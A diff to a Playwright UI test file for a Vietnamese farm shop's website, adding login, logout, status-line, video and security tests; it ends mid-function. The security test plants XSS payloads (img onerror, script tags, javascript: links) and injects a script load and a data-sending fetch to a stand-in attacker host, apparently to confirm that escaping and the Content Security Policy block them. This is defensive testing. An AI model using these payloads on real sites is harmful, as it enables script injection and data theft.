@@ -1,6 +1,6 @@
 // Thử giao diện bằng trình duyệt thật (Playwright + Chromium): bản xem thử trên máy tính, điện thoại,
 // và tên miền thật với Google giả lập. Không gọi Google thật, không gửi đơn thật.
-// Chạy: node _src/thu/thu-giao-dien.js  (đạt thì in "pc demo OK", "dt demo OK", "prod OK", "bang OK", "bai OK", "khach OK", "trang OK", "seo OK", "chu OK")
+// Chạy: node _src/thu/thu-giao-dien.js  (đạt thì in "pc demo OK", "dt demo OK", "prod OK", "bang OK", "bai OK", "khach OK", "trang OK", "seo OK", "chu OK", "khoa OK", "video OK")
 // Chỉ chạy vài bài: thêm tên, ví dụ  node _src/thu/thu-giao-dien.js trang chu.
 const {chromium}=require('playwright'),A=require('assert'),fs=require('fs'),path=require('path'),http=require('http'),os=require('os');
 const D=path.resolve(__dirname,'../..')+'/',O=path.join(os.tmpdir(),'thu-giao-dien')+'/';fs.mkdirSync(O,{recursive:true});
@@ -12,7 +12,7 @@ const CH=fs.readFileSync(D+'assets/shop-config.js','utf8'),ADMIN=(CH.match(/SHOP
 // Sản phẩm trong bản chụp và trang riêng của chúng: số lượng, tên, giá đổi theo cửa hàng nên bài thử không viết cứng
 const KHO=()=>JSON.parse(fs.readFileSync(D+'_src/sp_snapshot.json','utf8')).products,TRANG=JSON.parse(fs.readFileSync(D+'assets/sp-trang.json','utf8'));
 let U0;
-const errs=[];
+const errs=[],maVao=m=>m.sent.at(-1).replace(/<\/?code>/g,'').match(/quản lý: (\d+)/)[1];
 async function demo(b,n,vp){
  const c=await b.newContext({viewport:vp,hasTouch:n==='dt',isMobile:n==='dt'});let google=0;
  await c.route(/script\.google|youtube|ytimg/,r=>{if(/script\.google/.test(r.request().url()))google++;r.abort()});
@@ -43,7 +43,7 @@ async function demo(b,n,vp){
  await g.click('.row .sw input');await g.click('#toast button:text("Hoàn tác")');await g.waitForTimeout(300);A(await g.isChecked('.row .sw input'));
  // sắp xếp bằng phím + kéo
  await g.focus('.grip');await g.keyboard.press('ArrowDown');await g.waitForTimeout(250);A(!/Măng khô thử/.test(await g.textContent('.row')));
- const h=await g.locator('.grip').nth(1).boundingBox(),t=await g.locator('.row').nth(0).boundingBox();
+ await g.locator('.grip').nth(1).scrollIntoViewIfNeeded();const h=await g.locator('.grip').nth(1).boundingBox(),t=await g.locator('.row').nth(0).boundingBox();
  await g.mouse.move(h.x+8,h.y+30);await g.mouse.down();await g.mouse.move(t.x+5,t.y+5,{steps:6});await g.mouse.up();await g.waitForTimeout(250);
  A(/Măng khô thử/.test(await g.textContent('.row')),'kéo');
  // cửa hàng thấy sản phẩm, đặt thử, đơn vào quản lý
@@ -81,7 +81,7 @@ async function prod(b){ // tên miền thật + máy chủ giả lập
  useNew=false;await g.goto(U+'quan-ly.html');A(/chưa được bật/.test(await g.textContent('#app')));
  await g.goto(U+'dat-hang.html');await g.waitForSelector('.pcard');await g.waitForTimeout(200);A.deepEqual(calls,['cu']);A(await g.isHidden('#sp-tools'));A.equal(await g.locator('.demo-note').count(),0);
  useNew=true;await g.goto(U+'quan-ly.html');await g.click('.login .btn');await g.waitForSelector('.code');await g.screenshot({path:O+'pc-login.jpg',type:'jpeg'});
- await g.fill('.code',m.sent.at(-1).match(/\d{6}/)[0]);await g.waitForSelector('.row');
+ await g.fill('.code',maVao(m));await g.waitForSelector('.row');
  await g.click('a[href="#moi"]');await g.setInputFiles('.add-im input',D+'assets/img/spare_n6_cooked.webp');await g.waitForFunction(()=>document.querySelectorAll('.im:not(.up)').length===1);
  await g.fill('[name=name]','Măng luộc');await g.fill('[name=basePrice]','45000');await g.click('[data-save="1"]');await g.waitForSelector('.seo .note:visible');await g.click('[data-save="1"]');await g.waitForFunction(()=>document.querySelectorAll('.row').length===2);
  A.equal(m.files.length,1);A.equal(m.old.get().products.length,2);
@@ -169,15 +169,16 @@ async function bai(b){ // mục Bài viết: viết một bài từ trống tớ
  };
  await Promise.all([mot('pc',{width:1360,height:860}),mot('dt',{width:360,height:740})]);
  // tên miền thật, máy chủ giả lập
- const m=require('./gas-gia-lap.js').make(),c=await b.newContext({viewport:{width:1280,height:900}}),U='https://nongtraihanhphuc.com/';let web=JSON.parse(fs.readFileSync(D+'assets/bai-viet.json','utf8')).filter(x=>!x.id),cu=true;
+ const m=require('./gas-gia-lap.js').make(),c=await b.newContext({viewport:{width:1280,height:900}}),U='https://nongtraihanhphuc.com/';let web=JSON.parse(fs.readFileSync(D+'assets/bai-viet.json','utf8')).filter(x=>!x.id),cu=true,may=null; // may: GitHub đang trả lời gì về máy tự cập nhật
  m.ql.run('MailApp.getRemainingDailyQuota=()=>1;UrlFetchApp.getRequest=()=>1;caiDatQuanLy()');
  await c.route('**/*',r=>{const u=new URL(r.request().url()),q=r.request(),f=D+decodeURIComponent(u.pathname.slice(1));
   if(u.host==='script.google.com'){const t=m.ql.post(JSON.parse(q.postData()));if(cu)delete t.posts;return r.fulfill({headers:{'access-control-allow-origin':'*'},json:t})}
+  if(u.host==='api.github.com'){A.equal(q.method(),'GET');return may?r.fulfill({headers:{'access-control-allow-origin':'*'},json:/\/issues\?/.test(u.href)?may.thu:{workflow_runs:may.luot}}):r.fulfill({status:403})}
   if(u.host!=='nongtraihanhphuc.com')return r.abort();
   if(f.endsWith('bai-viet.json'))return r.fulfill({json:web});if(f.endsWith('shop-config.js'))return r.fulfill({contentType:'text/javascript',body:CH.replace(/SHOP_ADMIN_API = "[^"]*"/,'SHOP_ADMIN_API = "'+ADMIN+'"')});
   return fs.existsSync(f)?r.fulfill({path:f}):r.fulfill({status:404})});
  await c.addInitScript(tuLen,false);const g=await c.newPage();g.on('pageerror',e=>errs.push('bai that: '+e.message));const muc=g.locator('#ql-nav a[href="#bai-viet"]'),tt=()=>g.textContent('.rows .row-t span');
- await g.goto(U+'quan-ly.html');await g.click('.login .btn');await g.waitForSelector('.code');await g.fill('.code',m.sent.at(-1).match(/\d{6}/)[0]);await g.waitForSelector('.row');A(await muc.isHidden(),'máy chủ bản cũ chưa có phần bài viết thì không hiện mục này');
+ await g.goto(U+'quan-ly.html');await g.click('.login .btn');await g.waitForSelector('.code');await g.fill('.code',maVao(m));await g.waitForSelector('.row');A(await muc.isHidden(),'máy chủ bản cũ chưa có phần bài viết thì không hiện mục này');
  cu=false;await g.reload();await g.waitForSelector('.row');await muc.click();await g.click('a.btn[href="#viet-bai"]');await soan(g);await g.click('[data-save="1"]');await g.waitForSelector('#cu .row');A.equal(await tt(),'Đang chờ lên web');A(/^1 bài đang chờ\. Nhắn Claude/.test(await g.textContent('#cho')));A(/^Đã lưu\. Nhắn Claude/.test(await g.textContent('#toast')));
  const d=m.ql.get({bai:'1'}).posts[0];A.equal(m.files.length,2);A(d.html.includes(d.bia.slice(0,-1).replace(/\d+(&|$).*/,''))&&!/demo:/.test(d.html+d.bia),d.html);
  // máy dựng trang đọc lại đúng từng chữ cái khung soạn đã lưu (chỉ đổi link ảnh thành tên ảnh trên web)
@@ -185,7 +186,20 @@ async function bai(b){ // mục Bài viết: viết một bài từ trống tớ
  // trang quản lý biết bài đã lên web chưa
  web=[{diaChi:d.diaChi,tieuDe:d.tieuDe,tomTat:d.tomTat,nhom:d.nhom,anh:'x',id:d.id,luc:d.capNhat},...web];await c.addInitScript(tuLen,true);await g.reload();await g.waitForSelector('#cu .row');A.equal(await tt(),'Đang hiện trên web');
  await g.click('.row .row-t');await g.waitForSelector('.so-b figure');await g.click('.so-b p');await g.keyboard.type('Thêm. ');await g.click('[data-save="1"]');await g.waitForSelector('#cu .row');A.equal(await tt(),'Đang hiện, bản sửa đang chờ lên');A(/^Đã lưu\. Web sẽ đổi theo, thường trong khoảng 1 giờ\./.test(await g.textContent('#toast')));A.equal(await g.textContent('#cho'),'');
+ // phần chấm SEO có hỏng thì bài vẫn mở và lưu được
+ await g.evaluate(()=>{window.chamCu=SEO.baiViet;SEO.baiViet=()=>{throw new Error('thử hỏng phần chấm')}});await g.click('.row .row-t');await g.waitForSelector('.so-b figure');A(await g.isHidden('.seo')&&await g.isHidden('.seo-nut'));await g.click('.so-b p');await g.keyboard.type('Nữa. ');await g.click('[data-save="1"]');await g.waitForSelector('#cu .row');A(/Nữa\. /.test(m.ql.get({bai:'1'}).posts[0].html));await g.evaluate(()=>{SEO.baiViet=chamCu});
  await g.click('.row .sw input');await g.waitForFunction(()=>/đang chờ gỡ/.test(document.querySelector('.rows .row-t span').textContent));A.equal(m.ql.get({bai:'1'}).posts.length,0);
+ // dòng tình trạng máy: GitHub không trả lời thì không hiện gì; máy chạy bình thường; máy báo có bài chưa lên được (chữ trong thư không được chạy thành mã); máy nghỉ lâu
+ A.equal(await g.locator('.tt').count(),0);const luc=p=>new Date(Date.now()-p*6e4).toISOString(),luot=(p,x)=>({status:'completed',conclusion:'success',updated_at:luc(p),...x}),mo=async(x,muc='bai-viet')=>{may=x;await g.goto(U+'quan-ly.html#'+muc);await g.reload();await g.waitForSelector('.tt');return g.locator('.tt')};
+ let t=await mo({thu:[],luot:[luot(20),luot(65)]});A(/^Máy đưa bài và trang sản phẩm lên web: chạy lần cuối lúc \d\d:\d\d( ngày \d+\/\d+)?, không có lỗi\.$/.test(await t.textContent()),await t.textContent());A(/hint/.test(await t.getAttribute('class')));
+ t=await mo({thu:[],luot:[luot(0,{status:'in_progress',conclusion:null}),luot(65)]},'san-pham');A(/đang chạy\.$/.test(await t.textContent()));A.equal(await t.count(),1);
+ const thu={title:'Máy tự cập nhật web cần xem lại',body:'Thưa Ngài, từ lúc 02:00 máy chưa đưa được lên web:\n\n- Bài “Một <img src=x onerror=alert(1)>”: có link tới trang không còn trên web.\n- Sản phẩm “Hai”: có ảnh không mở được.\n\nNgài vào [trang quản lý](https://nongtraihanhphuc.com/quan-ly.html) sửa, **rồi** lưu lại.\n\n<details><summary>Chi tiết cho người sửa</summary>\n\nLỖI\n</details>\n\n<!-- muc x -->'};
+ t=await mo({thu:[{title:'Chuyện khác',body:'không hiện'},thu],luot:[luot(20)]});A.deepEqual(await t.locator('p,li').allTextContents(),['Thưa Ngài, từ lúc 02:00 máy chưa đưa được lên web:','Bài “Một <img src=x onerror=alert(1)>”: có link tới trang không còn trên web.','Sản phẩm “Hai”: có ảnh không mở được.','Ngài vào trang quản lý sửa, rồi lưu lại.']);A.equal(await t.locator('img').count(),0);A(/note/.test(await t.getAttribute('class')));
+ await g.screenshot({path:O+'pc-tinh-trang.jpg',type:'jpeg'});t=await mo({thu:[],luot:[luot(5,{conclusion:'failure'}),luot(400)]});A(/đang nghỉ từ/.test(await t.textContent()));A.equal(await t.locator('a').getAttribute('href'),'https://github.com/lephongmaster/nongtraihanhphuc-website/actions/workflows/tu-dong.yml');
+ // bài đang chờ: máy đưa lên xong thì danh sách tự đổi, không phải tải lại trang
+ const g2=await c.newPage();g2.on('pageerror',e=>errs.push('bai cho: '+e.message));await g2.clock.install();web=web.filter(x=>!x.id);m.ql.post({action:'hienBai',id:d.id,value:true,token:JSON.parse(await g.evaluate(()=>localStorage.getItem('nthp_ql_phien')))});
+ await g2.goto(U+'quan-ly.html#bai-viet');await g2.waitForSelector('#cu .row');const t2=()=>g2.textContent('.rows .row-t span');A.equal(await t2(),'Đang chờ lên web');await g2.clock.runFor(95000);A.equal(await t2(),'Đang chờ lên web');
+ const s=m.ql.get({bai:'1'}).posts[0];web=[{diaChi:s.diaChi,tieuDe:s.tieuDe,tomTat:s.tomTat,nhom:s.nhom,anh:'x',id:s.id,luc:s.capNhat},...web];await g2.clock.runFor(95000);await g2.waitForFunction(()=>/Đang hiện trên web/.test(document.querySelector('.rows .row-t span').textContent));A(/đã lên web\.$/.test(await g2.textContent('#toast')));
  console.log('bai OK');await c.close();
 }
 async function khach(b){ // khách mở link sản phẩm mới đăng, Google trả lời chậm; ảnh bìa video YouTube; dải ảnh nhỏ
@@ -234,7 +248,7 @@ async function khach(b){ // khách mở link sản phẩm mới đăng, Google t
 async function moTrang(b,js,ds,ten,rong=390){
  const c=await b.newContext({viewport:{width:rong,height:844},javaScriptEnabled:js});
  await c.route('**/*',r=>{const u=new URL(r.request().url()),f=D+decodeURIComponent(u.pathname.slice(1));
-  if(u.host==='script.google.com'){moTrang.goi++;return setTimeout(()=>r.fulfill({headers:{'access-control-allow-origin':'*'},json:{ok:true,products:ds().map(p=>({badge:'',soldOut:false,old:0,cat:'',...p}))}}).catch(()=>{}),400)}
+  if(u.host==='script.google.com'){moTrang.goi++;const tra=()=>r.fulfill({headers:{'access-control-allow-origin':'*'},json:{ok:true,products:ds().map(p=>({badge:'',soldOut:false,old:0,cat:'',...p}))}}).catch(()=>{});return moTrang.giu?moTrang.giu.then(tra):setTimeout(tra,400)} // giu: bài thử tự định lúc nào máy chủ trả lời
   if(u.host==='nongtraihanhphuc.com')return fs.existsSync(f)?r.fulfill({path:f}):r.fulfill({status:404});
   return r.request().resourceType()==='image'?r.fulfill({contentType:'image/svg+xml',body:'<svg xmlns="http://www.w3.org/2000/svg" width="1200" height="900"/>'}):r.abort()}); // ảnh máy chưa kịp chép về web
  const g=await c.newPage();g.on('pageerror',e=>errs.push(ten+': '+e.message));return g;
@@ -297,7 +311,7 @@ async function seo(b){ // địa chỉ Google đọc; giá đổi thì mọi ch�
   A.equal(await g1.locator('.pd-ctl .chip.on').count(),0);const F=g1.locator('#pd-order-form');A(/Chọn phân loại/.test(await F.locator('.form-hint').textContent()));await g1.click('.pd-ctl .chip >> nth=0');A(/Còn thiếu họ tên/.test(await F.locator('.form-hint').textContent()))}
  list=KHO();const SP=list.find(p=>p.id==='TQ01');
  // hết hàng đúng lúc khách đang mở trang: nút mua và thanh mua biến mất, trang không báo lỗi
- SP.soldOut=true;await quen();await g1.goto(U+'san-pham.html');await g1.evaluate(()=>document.querySelector('.pd-now').scrollIntoView());
+ SP.soldOut=true;await quen();let traLoi;moTrang.giu=new Promise(k=>traLoi=k);await g1.goto(U+'san-pham.html');await g1.evaluate(()=>document.querySelector('.pd-now').scrollIntoView());traLoi();moTrang.giu=null;
  await g1.waitForSelector('.pd-out');await g1.waitForTimeout(250);A.equal(await g1.locator('.pd-now,.pd-bar.on').count(),0);SP.soldOut=false;await quen();
  // biểu mẫu nói rõ thiếu gì, sai gì
  await g1.goto(U+'san-pham.html');const F=g1.locator('#pd-order-form'),h=()=>F.locator('.form-hint').textContent(),i=n=>F.locator('[name='+n+']');
@@ -305,17 +319,105 @@ async function seo(b){ // địa chỉ Google đọc; giá đổi thì mọi ch�
  await i('phone').fill('091234567');A(/đúng 10 chữ số \(bạn đang nhập 9 số\)/.test(await h()));await i('name').focus();A(await F.locator('.form-hint.loi').count());await i('phone').fill('0912345678');A.equal(await h(),'');A(await F.locator('[type=submit]').isEnabled());
  console.log('seo OK');await g1.context().close();
 }
-async function chu(b){ // khoảng số ("6–8 tháng") nằm trong thẻ .nb để không bị tách dòng: cỡ, màu, kiểu chữ phải giống hệt chữ quanh nó, ở mọi trang
+async function chu(b){ // khoảng số ("6–8 tháng") nằm trong thẻ .nb để không bị tách dòng: cỡ, màu, kiểu chữ phải giống hệt chữ quanh nó, ở mọi trang; không trang nào tràn ngang trên điện thoại
  const c=await b.newContext({viewport:{width:390,height:844}});let n=0;
  await c.route('**/*',r=>{const u=new URL(r.request().url()),f=D+decodeURIComponent(u.pathname.slice(1));return u.host==='nongtraihanhphuc.com'&&fs.existsSync(f)?r.fulfill({path:f}):r.abort()});
  const g=await c.newPage();
  for(const p of[...fs.readdirSync(D),...fs.readdirSync(D+'kien-thuc').map(x=>'kien-thuc/'+x)].filter(x=>x.endsWith('.html')&&!/^(google|quan-ly)/.test(x))){
   await g.goto('https://nongtraihanhphuc.com/'+p);const r=await g.evaluate(()=>{const K=['color','fontSize','fontWeight','lineHeight','letterSpacing','fontFamily','textTransform'];
    return [...document.querySelectorAll('.nb')].map(x=>{const a=getComputedStyle(x),b=getComputedStyle(x.parentElement);return a.display==='inline'&&a.margin==='0px'&&a.padding==='0px'&&K.every(k=>a[k]===b[k])?'':x.textContent})});
-  n+=r.length;A.deepEqual(r.filter(Boolean),[],p+': khoảng số khác kiểu chữ quanh nó')}
+  n+=r.length;A.deepEqual(r.filter(Boolean),[],p+': khoảng số khác kiểu chữ quanh nó');const w=await g.evaluate(()=>[document.documentElement.scrollWidth,innerWidth]);A(w[0]<=w[1],p+' tràn ngang '+w)}
  A(n>200);console.log('chu OK');await c.close();
 }
+async function khoa(b){ // đăng nhập, đăng xuất, chữ độc trong mọi ô, trang bị nhúng vào khung, và luật "chỉ chạy mã của web" ở mọi trang
+ const m=require('./gas-gia-lap.js').make(),U='https://nongtraihanhphuc.com/',LA='https://trang-la.example/',H={'access-control-allow-origin':'*'},ra=[];
+ m.ql.run('MailApp.getRemainingDailyQuota=()=>1;UrlFetchApp.getRequest=()=>1;caiDatQuanLy()');
+ const may=async()=>{const c=await b.newContext({viewport:{width:1280,height:900}});await c.route('**/*',r=>{const q=r.request(),u=new URL(q.url()),f=D+(u.pathname.endsWith('/')?decodeURIComponent(u.pathname.slice(1))+'index.html':decodeURIComponent(u.pathname.slice(1)));
+   if(u.origin+'/'===U)return f.endsWith('shop-config.js')?r.fulfill({contentType:'text/javascript',body:CH.replace(/SHOP_ADMIN_API = "[^"]*"/,'SHOP_ADMIN_API = "'+ADMIN+'"')}):fs.existsSync(f)?r.fulfill({path:f}):r.fulfill({status:404,body:''});
+   if(u.host==='script.google.com'){const s=u.href.startsWith(ADMIN)?m.ql:m.old;return r.fulfill({headers:H,json:q.method()==='POST'?s.post(JSON.parse(q.postData())):s.get(Object.fromEntries(u.searchParams))})}
+   if(u.origin+'/'===LA)return r.fulfill({contentType:'text/html',body:'<iframe src="'+U+'quan-ly.html" width="900" height="700"></iframe>'});
+   ra.push(u.href);return /ytimg|googleusercontent|drive\.google/.test(u.host)?r.fulfill({contentType:'image/svg+xml',body:'<svg xmlns="http://www.w3.org/2000/svg" width="1200" height="1200"/>'}):r.fulfill({contentType:'text/html',body:''})});
+  const g=await c.newPage();g.on('pageerror',e=>errs.push('khoa: '+e.message));g.on('console',x=>{if(/Content Security Policy/i.test(x.text())&&!g.thu)errs.push('khoa '+g.url()+': '+x.text().slice(0,200))});return g};
+ const xin=async g=>{await g.click('.login .btn');await g.waitForSelector('.code')},vao=async g=>{await g.goto(U+'quan-ly.html');await xin(g);await g.fill('.code',maVao(m));await g.waitForSelector('.row')};
+ // gõ sai thì báo, dán cả tin nhắn thì tự nhận ra mã; đăng xuất rồi vào lại vẫn là máy quen
+ const g=await may();await g.goto(U+'quan-ly.html');A(await g.isHidden('#ql-out'));await xin(g);A(/Nhập mã 8 số/.test(await g.textContent('.login h1')));await g.screenshot({path:O+'pc-login.jpg',type:'jpeg'});
+ await g.fill('.code','1234');await g.click('.login .btn');A(/Mã có 8 chữ số/.test(await g.textContent('.err')));await g.fill('.code',maVao(m)==='11111111'?'22222222':'1111 1111');await g.waitForFunction(()=>/còn 4 lần/.test(document.querySelector('.err').textContent));
+ await g.fill('.code',m.mail.at(-1).body);await g.waitForSelector('.row');A(/máy mới/.test(m.sent.at(-1)));
+ await g.locator('#ql-out').scrollIntoViewIfNeeded();await g.screenshot({path:O+'pc-dang-xuat.jpg',type:'jpeg'});await g.click('#ql-out button >> nth=0');await g.waitForSelector('.login');A.equal(await g.evaluate(()=>localStorage.getItem('nthp_ql_phien')),null);A(await g.isHidden('#ql-nav'));
+ m.tua(61e3);const n=m.sent.length;await xin(g);await g.fill('.code',maVao(m));await g.waitForSelector('.row');A.equal(m.sent.length,n+1,'máy quen vào lại thì không báo có máy mới');
+ // đăng xuất các máy khác
+ m.tua(61e3);const g2=await may();await vao(g2);await g.click('#ql-out [data-a=khac]');await g.waitForSelector('#toast:has-text("Đã đăng xuất các máy khác")');await g2.reload();await g2.waitForSelector('.login');await g.reload();await g.waitForSelector('.row');
+ // chữ độc trong đơn hàng, sản phẩm, bài viết: chỉ hiện thành chữ
+ const DOC='"><img src=x onerror=window.__hack=1><svg onload=window.__hack=1>\'';
+ for(const [i,x] of [DOC,"<script>window.__hack=1</script>",'javascript:window.__hack=1'].entries())A(m.old.post({name:x,phone:'091234567'+i,address:x+' địa chỉ',note:x,items:[{id:'TQ01',variant:'Cây giống',qty:5}]}).ok);
+ const S=m.sheets,k=await g.evaluate(()=>JSON.parse(localStorage.getItem('nthp_ql_phien'))),p=(a,o)=>m.ql.post({action:a,token:k,...o});
+ A(p('luu',{isNew:true,product:{id:'DOC1',name:DOC,unit:DOC,desc:DOC+'\n- '+DOC,cat:DOC,badge:DOC,show:true,images:['https://x.example/a.jpg?"onerror=1'],variants:[{name:DOC,tiers:[{min:1,price:1000}]}]}}).ok);A(p('luuBai',{post:{id:'BV1',tieuDe:DOC,nhom:DOC,tomTat:DOC,html:DOC,diaChi:DOC,video:'https://youtu.be/'+DOC}}).ok);
+ S.SanPham.d[2][5]='"><img src=x onerror=window.__hack=1>';S.DonHang.d[1][8]=DOC;m.tua(61e3);
+ const sach=async(t,o=g)=>{A.equal(await o.evaluate(()=>window.__hack),undefined,'mã độc chạy được ở '+t);A.equal(await o.locator('img[src="x"],svg[onload]').count(),0,'chữ độc thành thẻ ở '+t)};
+ await g.goto(U+'quan-ly.html');await g.reload();await g.waitForSelector('.row >> nth=1');await sach('danh sách');A(/onerror/.test(await g.textContent('.rows')));await g.click('.row:has-text("onerror") .more-b');await sach('menu');await g.keyboard.press('Escape');
+ await g.click('.row:has-text("onerror") .row-t');await g.waitForSelector('form.ed');await g.waitForTimeout(400);await sach('sửa sản phẩm');await g.goto(U+'quan-ly.html#don-hang');await g.waitForSelector('.od');await g.waitForTimeout(300);await sach('đơn hàng');A(/onerror/.test(await g.textContent('#app')));
+ await g.goto(U+'quan-ly.html#bai-viet');await g.waitForSelector('.row');await sach('danh sách bài');await g.goto(U+'quan-ly.html#sua-bai=BV1');await g.waitForTimeout(700);await sach('sửa bài');
+ const kh=await may();await kh.goto(U+'dat-hang.html');await kh.waitForFunction(()=>/onerror/.test(document.querySelector('#sp-grid').textContent));await sach('đặt mua',kh);await kh.goto(U+'sp.html?id=DOC1');await kh.waitForSelector('.pd-info h1');await kh.waitForTimeout(400);await sach('trang sản phẩm',kh);
+ // mọi trang: mở được, xem được video, và mã lạ chen vào trang thì không chạy, không gửi được gì ra ngoài
+ for(const x of[...fs.readdirSync(D),...fs.readdirSync(D+'kien-thuc').map(x=>'kien-thuc/'+x)].filter(x=>x.endsWith('.html')&&!/^google/.test(x))){
+  await kh.goto(U+x);await kh.waitForTimeout(60);const o=kh.locator('.g-item:visible').first();
+  if(await o.count()){await o.click();await kh.waitForSelector('#lb.on iframe');A(ra.some(u=>/youtube-nocookie/.test(u)));await kh.click('.lb-x');A.equal(await kh.locator('#lb.on').count(),0);await o.click();await kh.mouse.click(5,5);A.equal(await kh.locator('#lb.on,#lbf iframe').count(),0,'bấm ra ngoài thì đóng video')}
+  kh.thu=true;const r=await kh.evaluate(async()=>{document.body.insertAdjacentHTML('beforeend','<img src="x" onerror="window.__hack=1"><a id="jl" href="javascript:window.__hack=1">x</a>');document.getElementById('jl').click();
+   for(const [k,v] of [['textContent','window.__hack=1'],['src','https://ke-xau.example/a.js']]){const s=document.createElement('script');s[k]=v;document.body.append(s)}
+   let gui=0;await fetch('https://ke-xau.example/gui?x=1').then(()=>{gui=1},()=>{});await new Promise(k=>setTimeout(k,120));return[window.__hack,gui]});
+  A.deepEqual(r,[undefined,0],x+' chưa chặn mã lạ');await kh.goto('about:blank');kh.thu=false}
+ A(!ra.some(u=>/ke-xau/.test(u)));
+ // trang quản lý bị trang khác nhúng vào khung: không hiện gì để bấm nhầm
+ const kx=await may();await kx.goto(LA);const f=kx.frameLocator('iframe');await f.locator('h2').waitFor();A(/cửa sổ riêng/.test(await f.locator('#app').textContent()));A.equal(await f.locator('.login,.row').count(),0);
+ console.log('khoa OK');for(const x of[g,g2,kh,kx])await x.context().close();
+}
+async function video(b){ // mục Video: hỏi có đưa video mới lên web không; Có, Không, hoàn tác, chọn nhóm, đổi nhóm, tắt, video máy không hỏi; mất mạng, hết phiên, máy chủ bản cũ, tên video chứa mã độc
+ const the=g=>g.$$eval('#hoi .hoi',a=>a.map(x=>x.dataset.id)),dong=(g,id)=>g.locator('#vd .row[data-id="'+id+'"]'),tt=(g,id)=>dong(g,id).locator('.row-t span').textContent(),bao=g=>g.textContent('#toast span'),nut=(g,id,a)=>g.click('#hoi .hoi[data-id="'+id+'"] [data-a='+a+']'),so=async g=>await g.isHidden('#ql-video')?0:+await g.textContent('#ql-video');
+ const tran=async(g,n)=>{const w=await g.evaluate(()=>[document.documentElement.scrollWidth,innerWidth]);A(w[0]<=w[1],n+' mục Video tràn ngang '+w)};
+ const mot=async(n,vp)=>{ // bản xem thử
+  const c=await b.newContext({viewport:vp,hasTouch:n==='dt',isMobile:n==='dt'}),la=[];await c.route('**/*',r=>{const u=r.request().url();if(u.startsWith(U0)||/^data:/.test(u))return r.continue();la.push(u);r.abort()});
+  const g=await c.newPage();g.on('pageerror',e=>errs.push('video '+n+': '+e.message));const M1='rY_yhNt1w0I',M2='wiHeYPH8TF0',M3='rIlSxRzvY7k';
+  await g.goto(U0+'quan-ly.html');await g.waitForSelector('#hoi .hoi');A.deepEqual(await the(g),[M1],'trang đầu chỉ hỏi video mới nhất');A.equal(await so(g),2);A(/^Kênh có 2 video mới$/.test(await g.textContent('#hoi h2')));A.equal(await g.locator('.rows .row').count(),KHO().length+3);await tran(g,n);
+  await g.click('#hoi a[href="#video"]');await g.waitForSelector('#vd .row');A.deepEqual(await the(g),[M1,M2]);await tran(g,n);A.equal(await g.locator('#vd .row').count(),30);const con=async()=>(await g.locator('#vd-them button').count())?await g.click('#vd-them button')||true:false;while(await con());
+  const tong=await g.locator('#vd .row').count();A.equal(tong,JSON.parse(fs.readFileSync(D+'assets/video.json','utf8')).web.length-3);
+  await nut(g,M1,'co');await g.waitForSelector('#toast button');A(/^Đã nhận\. Đây là bản xem thử/.test(await bao(g)));A.deepEqual(await the(g),[M2]);A.equal(await so(g),1);A.equal(await tt(g,M1),'Đang chờ lên web');await g.click('#toast button');await g.waitForFunction(()=>document.querySelectorAll('#hoi .hoi').length===2);A.equal(await dong(g,M1).count(),0);
+  await nut(g,M2,'co');A(/Chọn nhóm/.test(await g.textContent('.hoi[data-id='+M2+'] .err')));A.deepEqual(await the(g),[M1,M2]);await g.selectOption('.hoi[data-id='+M2+'] select','cham-soc');A.equal(await g.textContent('.hoi[data-id='+M2+'] .err'),'');await nut(g,M2,'co');await g.waitForFunction(()=>document.querySelectorAll('#hoi .hoi').length===1);A(/Chăm sóc/.test(await dong(g,M2).locator('small').textContent()));
+  await nut(g,M1,'khong');await g.waitForFunction(()=>!document.querySelector('#hoi .hoi'));A.equal(await so(g),0);A.equal(await tt(g,M1),'Không đưa lên web');A(!await dong(g,M1).locator('input').isChecked());
+  // đổi ý: bật lại, đổi nhóm, tắt một video đang có rồi hoàn tác
+  await dong(g,M1).locator('.sw input').click();await g.waitForFunction(i=>/chờ lên/.test(document.querySelector('#vd .row[data-id="'+i+'"] span').textContent),M1);const C=await g.locator('#vd .row:has(span:text-is("Đang hiện trên web"))').first().getAttribute('data-id');
+  await dong(g,C).locator('.more-b').click();await tran(g,n);const nh=await dong(g,C).locator('select').evaluate(o=>[...o.options].map(x=>x.value).find(x=>x&&x!==o.value&&!o.value.includes(x)));await dong(g,C).locator('select').selectOption(nh);await g.waitForFunction(i=>/chờ đổi nhóm/.test(document.querySelector('#vd .row[data-id="'+i+'"] span').textContent),C);await g.waitForTimeout(300);await g.click('#toast button');await g.waitForFunction(i=>/^Đang hiện trên web$/.test(document.querySelector('#vd .row[data-id="'+i+'"] span').textContent),C);
+  await dong(g,C).locator('.sw input').click();await g.waitForFunction(i=>/chờ gỡ/.test(document.querySelector('#vd .row[data-id="'+i+'"] span').textContent),C);
+  // video máy không hỏi: bấm Đưa lên thì hỏi, có chọn nhóm
+  await g.click('#vd-bo summary');await tran(g,n);await g.click('#vd-bo .row[data-id='+M3+'] button');A.deepEqual(await the(g),[M3]);await nut(g,M3,'co');if(await g.locator('.hoi').count()){await g.selectOption('.hoi select','trong-tre').catch(()=>g.selectOption('.hoi select',{index:1}));await nut(g,M3,'co')}await g.waitForFunction(()=>!document.querySelector('#hoi .hoi'));A.equal(await tt(g,M3),'Đang chờ lên web');A.equal(await g.locator('#vd-bo details').count(),0);
+  // lọc, tìm không dấu, mở lại trang vẫn nhớ
+  await g.click('.cats [data-f=cho]');A.deepEqual((await g.$$eval('#vd .row',a=>a.map(x=>x.dataset.id))).sort(),[C,M1,M2,M3].sort());await g.click('.cats [data-f=all]');await g.fill('input[type=search]','cham soc');A(await g.locator('#vd .row').count()>0);await g.fill('input[type=search]','khongcotennay');A(/Không tìm thấy/.test(await g.textContent('#vd')));
+  await g.reload();await g.waitForSelector('#vd .row');A.equal(await g.locator('#hoi .hoi').count(),0);await g.click('.cats [data-f=cho]');A.equal(await tt(g,M2),'Đang chờ lên web');await tran(g,n);A.deepEqual(la.filter(u=>!/ytimg/.test(u)),[],'bản xem thử không được gửi gì ra ngoài');await c.close();
+ };
+ await Promise.all([mot('pc',{width:1360,height:860}),mot('dt',{width:360,height:740})]);
+ // tên miền thật, máy chủ giả lập
+ const m=require('./gas-gia-lap.js').make(),c=await b.newContext({viewport:{width:390,height:844},hasTouch:true,isMobile:true}),U='https://nongtraihanhphuc.com/',DOC='"><img src=x onerror=window.__hack=1><svg onload=window.__hack=1>\'',V=i=>'video'+String(i).padStart(6,'0'),v=(id,t,k)=>({id,t,d:'2026-12-2'+(id.charCodeAt(10)%10)+'T01:00:00Z',nhom:['trong-tre'],...k});
